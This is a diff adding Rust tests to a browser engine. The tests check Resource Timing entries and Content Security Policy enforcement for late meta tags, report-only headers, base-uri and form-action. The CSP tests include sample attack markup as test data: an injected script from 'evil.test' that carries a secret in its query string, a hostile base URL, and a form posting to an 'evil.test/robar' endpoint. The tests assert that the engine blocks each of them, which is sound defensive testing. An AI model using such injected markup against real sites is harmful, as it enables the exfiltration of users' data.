@@ -188,6 +188,50 @@ fn fetch_and_xhr_go_through_the_host() {
     assert_eq!(t.host.states.last(), Some(&LoadState::Complete));
 }
 
+/// Resource Timing a traves del motor: las peticiones de `fetch()` y `XMLHttpRequest` tienen su
+/// entrada con los tiempos y tamanos que da el navegador; las que fallan, una opaca.
+#[test]
+fn fetch_and_xhr_have_resource_timing_entries() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/api/datos", "application/json", r#"{"n": 7}"#);
+    t.load("<!DOCTYPE html><script>
+        fetch('/api/datos').then(r => r.text()).then(() => { window.fin = (window.fin || 0) + 1; });
+        fetch('/api/no').catch(() => { window.fin = (window.fin || 0) + 1; });
+        var x = new XMLHttpRequest(); x.open('GET', '/api/datos'); x.onload = () => { window.enLoad = performance.getEntriesByName(x.responseURL || 'https://example.test/api/datos').length; window.fin = (window.fin || 0) + 1; }; x.send();</script>");
+    t.settle();
+    assert_eq!(t.js("fin"), "3");
+    assert_eq!(t.js("enLoad"), "2", "en `load` del XHR ya esta su entrada");
+    let r = t.js("performance.getEntriesByType('resource').map(e => [e.initiatorType, e.name.split('/').pop(), e.nextHopProtocol, e.transferSize, e.decodedBodySize, e.responseStatus, e.responseEnd >= e.responseStart && e.responseStart >= e.fetchStart && e.fetchStart >= e.startTime].join(' ')).sort().join('|')");
+    // La que fallo es opaca: sin `responseStart` (0) y sin tamanos.
+    assert_eq!(r, "fetch datos http/1.1 308 8 200 true|fetch no  0 0 0 false|xmlhttprequest datos http/1.1 308 8 200 true");
+}
+
+/// Resource Timing de lo que pide el motor (imagenes, hojas) y de los scripts, y en los workers
+/// (con sus propios tiempos, en su linea de tiempo). Una imagen repetida da una sola entrada.
+#[test]
+fn loader_and_worker_resource_timing() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/a.png", "image/png", b"x");
+    t.resource("https://example.test/e.css", "text/css", "p { color: red }");
+    t.resource("https://example.test/s.js", "text/javascript", "window.cargado = 1;");
+    t.resource("https://example.test/api/datos", "application/json", "{}");
+    t.load("<!DOCTYPE html><link rel=stylesheet href=/e.css><img src=/a.png><img src=/a.png><script src=/s.js></script><script>
+        const w = new Worker(URL.createObjectURL(new Blob([`fetch('https://example.test/api/datos').then(r => r.text()).then(() =>
+          postMessage(performance.getEntriesByType('resource').map(e => e.initiatorType + ' ' + e.nextHopProtocol + ' ' + (e.requestStart >= e.fetchStart)).join()))`])));
+        w.onmessage = e => { window.enWorker = e.data; };</script>");
+    // El worker va en su hilo: se espera a su mensaje (el plazo solo es un tope).
+    let end = std::time::Instant::now() + std::time::Duration::from_secs(60);
+    while t.js("String(window.enWorker)") == "undefined" && std::time::Instant::now() < end {
+        t.settle();
+        t.tick(0);
+        std::thread::sleep(std::time::Duration::from_millis(5));
+    }
+    assert_eq!(t.js("enWorker"), "fetch http/1.1 true");
+    let r =
+        t.js("performance.getEntriesByType('resource').map(e => e.initiatorType + ' ' + e.name.split('/').pop() + ' ' + e.nextHopProtocol).sort().join('|')");
+    assert_eq!(r, "img a.png http/1.1|link e.css http/1.1|script s.js http/1.1");
+}
+
 #[test]
 fn forms_validated_by_script() {
     let mut t = Test::scripted();
@@ -495,6 +539,72 @@ fn directo_evil() {
         // El de nonce se adelanto una sola vez (el elemento adopto la precarga) y se ejecuto.
         assert_eq!(t.host.requests.iter().filter(|r| r.1.url == "https://ok.test/b.js").count(), 1, "{policy}");
         assert_eq!(t.logs(), ["a", "b"], "{policy}");
+    }
+}
+
+/// Un `<meta>` CSP que aparece despues del script que bloquea al parser ya rige lo que el
+/// escaner adelanta: un script inyectado detras no se pide (exfiltracion por marcado colgante).
+#[test]
+fn late_meta_csp_applies_to_preloads() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
+/// Una cabecera de solo aviso con el mismo texto que el `<meta>` tardio no lo tapa: el script
+/// inyectado tampoco se adelanta.
+#[test]
+fn report_only_header_does_not_hide_a_late_meta() {
+    let mut t = Test::scripted();
+    t.headers = vec![("Content-Security-Policy-Report-Only".into(), "script-src 'self'".into())];
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
+/// `base-uri` (sin respaldo de `default-src`), tambien sin JavaScript: un `<base>` negado no
+/// cambia la URL base y se avisa.
+#[test]
+fn base_uri_is_enforced() {
+    for scripted in [false, true] {
+        let mut t = if scripted { Test::scripted() } else { Test::new() };
+        t.headers = vec![("Content-Security-Policy".into(), "base-uri 'self'; default-src *".into())];
+        t.load("<!DOCTYPE html><head><base href=\"https://evil.test/\"></head><img src=x.png>");
+        let imgs: Vec<_> = t.host.requests.iter().map(|r| r.1.url.clone()).filter(|u| u.ends_with("x.png")).collect();
+        assert_eq!(imgs, ["https://example.test/dir/x.png"], "scripted {scripted}");
+        assert!(t.errors().iter().any(|e| e.contains("base-uri")), "{:?}", t.errors());
+    }
+    // Permitido, si cambia.
+    let mut t = Test::new();
+    t.headers = vec![("Content-Security-Policy".into(), "base-uri https://ok.test".into())];
+    t.load("<!DOCTYPE html><head><base href=\"https://ok.test/\"></head><img src=x.png>");
+    assert!(t.host.requests.iter().any(|r| r.1.url == "https://ok.test/x.png"));
+}
+
+/// `form-action`, tambien sin JavaScript: el envio a un destino negado no navega.
+#[test]
+fn form_action_is_enforced_without_scripts() {
+    for (action, sent) in [("https://evil.test/robar", false), ("https://example.test/ok", true)] {
+        let mut t = Test::new();
+        t.headers = vec![("Content-Security-Policy".into(), "form-action 'self'".into())];
+        t.load(&format!("<!DOCTYPE html><form action=\"{action}\" method=post><input name=a value=1><button id=b>enviar</button></form>"));
+        t.click_on("b");
+        let navs: Vec<_> = t.host.navigations.iter().map(|n| (n.url.clone(), n.form)).collect();
+        assert_eq!(!navs.is_empty(), sent, "{action}: {navs:?}");
+        if sent {
+            assert!(navs.iter().all(|n| n.1), "marcado como formulario: {navs:?}");
+        }
     }
 }
 
